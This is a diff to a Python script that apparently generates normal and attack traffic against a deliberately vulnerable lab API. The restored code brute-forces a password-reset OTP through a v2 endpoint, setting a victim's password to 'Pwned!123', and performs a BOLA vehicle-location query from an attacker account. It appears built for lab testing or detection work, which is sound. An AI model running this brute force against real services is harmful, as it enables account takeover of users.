@@ -98,4 +98,26 @@ def attacker_bola(tok):
 
 def attacker_otp_v2(victim_email):
     ua = "python-requests/2.31"
-    call("POST", WEB + "/identity/api/auth/forget-password", body={"email": victim_
+    # 2026-12-27 복원: 커밋된 파일이 이 줄 중간에서 잘려 있었다. 아래는 맨 위 설명(옛 v2 check-otp 15회 대입)대로 다시 쓴 것.
+    call("POST", WEB + "/identity/api/auth/forget-password", body={"email": victim_email}, ua=ua)
+    codes = []
+    for i in range(15):
+        s, _ = call("POST", WEB + "/identity/api/auth/v2/check-otp",
+                    body={"email": victim_email, "otp": f"{i:04d}", "password": "Pwned!123"}, ua=ua)
+        codes.append(s)
+        time.sleep(0.2)
+    return codes
+
+
+def main():
+    wait_ready()
+    users = [normal_user(n) for n in range(1, 4)]
+    normal_reset_v3(users[0][0])
+    _, atk_tok = signup_login(99, "python-requests/2.31")
+    n_bola = attacker_bola(atk_tok)
+    codes = attacker_otp_v2(users[1][0])
+    print(f"정상 사용자 {len(users)}명 · BOLA 차량 위치 조회 {n_bola}건 · v2 OTP 대입 응답 코드 {codes}")
+
+
+if __name__ == "__main__":
+    main()
